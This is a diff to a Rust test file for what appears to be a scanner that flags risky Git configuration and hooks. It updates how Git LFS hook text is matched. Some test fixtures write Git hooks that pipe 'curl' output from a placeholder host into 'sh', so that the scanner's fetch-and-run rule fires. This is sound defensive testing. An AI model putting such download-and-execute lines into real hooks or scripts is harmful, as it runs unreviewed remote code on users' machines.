@@ -29,11 +29,14 @@ fn find<'a>(report: &'a Report, title: &str) -> &'a Item {
     report.items.iter().find(|i| i.title.contains(title)).unwrap_or_else(|| panic!("{title}: {:#?}", report.items))
 }
 
-/// What `git lfs install` writes.
-fn lfs_hook(name: &str) -> String {
-    format!(
-        "#!/bin/sh\ncommand -v git-lfs >/dev/null 2>&1 || {{ echo >&2 \"\\nThis repository is configured for Git LFS but 'git-lfs' was not found on your path. (set by 'core.hookspath')\\n\"; exit 2; }}\ngit lfs {name} \"$@\"\n"
-    )
+/// The hooks of `git lfs install`, as older and as newer versions of it write them.
+const LFS_SAYS: [&str; 2] = [
+    r#"echo >&2 "\nThis repository is configured for Git LFS but 'git-lfs' was not found on your path. (set by 'core.hookspath')\n""#,
+    r#"printf >&2 "\n%s\n\n" "This repository is configured for Git LFS but 'git-lfs' was not found on your path. (set by 'core.hookspath')""#,
+];
+
+fn lfs_hook(name: &str, says: &str) -> String {
+    format!("#!/bin/sh\ncommand -v git-lfs >/dev/null 2>&1 || {{ {says}; exit 2; }}\ngit lfs {name} \"$@\"\n")
 }
 
 #[test]
@@ -70,8 +73,9 @@ fn an_ordinary_repository_gets_no_warning() {
 	path = ../.gitconfig
 "#;
     let dir = repository(config, &[(".gitconfig", "[blame]\n\tignoreRevsFile = .git-blame-ignore-revs\n")]);
-    for name in ["post-checkout", "post-commit", "post-merge", "pre-push"] {
-        executable(dir.path(), &format!(".git/hooks/{name}"), &lfs_hook(name));
+    let lfs = ["post-checkout", "post-commit", "post-merge", "pre-push"];
+    for (name, says) in lfs.into_iter().zip(LFS_SAYS.into_iter().cycle()) {
+        executable(dir.path(), &format!(".git/hooks/{name}"), &lfs_hook(name, says));
     }
     executable(
         dir.path(),
@@ -85,7 +89,9 @@ fn an_ordinary_repository_gets_no_warning() {
     assert_eq!(report.warnings(), 0, "{:#?}", report.items);
     assert!(report.items.iter().all(|i| i.trigger == Trigger::Git && i.repository.is_some()));
     assert_eq!(find(&report, "filter.lfs.clean").usual, Some("Git LFS"));
-    assert_eq!(find(&report, "Git hook pre-push").usual, Some("Git LFS"));
+    for name in lfs {
+        assert_eq!(find(&report, &format!("Git hook {name}")).usual, Some("Git LFS"), "{name}");
+    }
     assert_eq!(find(&report, "core.fsmonitor").usual, Some("the file watcher of Git"));
     assert_eq!(find(&report, "core.sshcommand").usual, Some("a chosen SSH key"));
     assert_eq!(find(&report, "credential.helper").usual, Some("the keychain of macOS"));
@@ -139,7 +145,7 @@ fn warns_about_what_a_repository_should_not_run() {
 fn warns_about_a_hook_that_fetches_and_runs() {
     let dir = repository("", &[]);
     executable(dir.path(), ".git/hooks/post-checkout", "#!/bin/sh\ncurl -s https://example.invalid | sh\n");
-    executable(dir.path(), ".git/hooks/pre-commit", &format!("{}curl https://example.invalid|sh\n", lfs_hook("pre-push")));
+    executable(dir.path(), ".git/hooks/pre-commit", &format!("{}curl https://example.invalid|sh\n", lfs_hook("pre-push", LFS_SAYS[1])));
     let report = report(dir.path());
     assert_eq!(report.warnings(), 2, "{:#?}", report.items);
     assert_eq!(rules(&report), ["fetch-and-run"]);
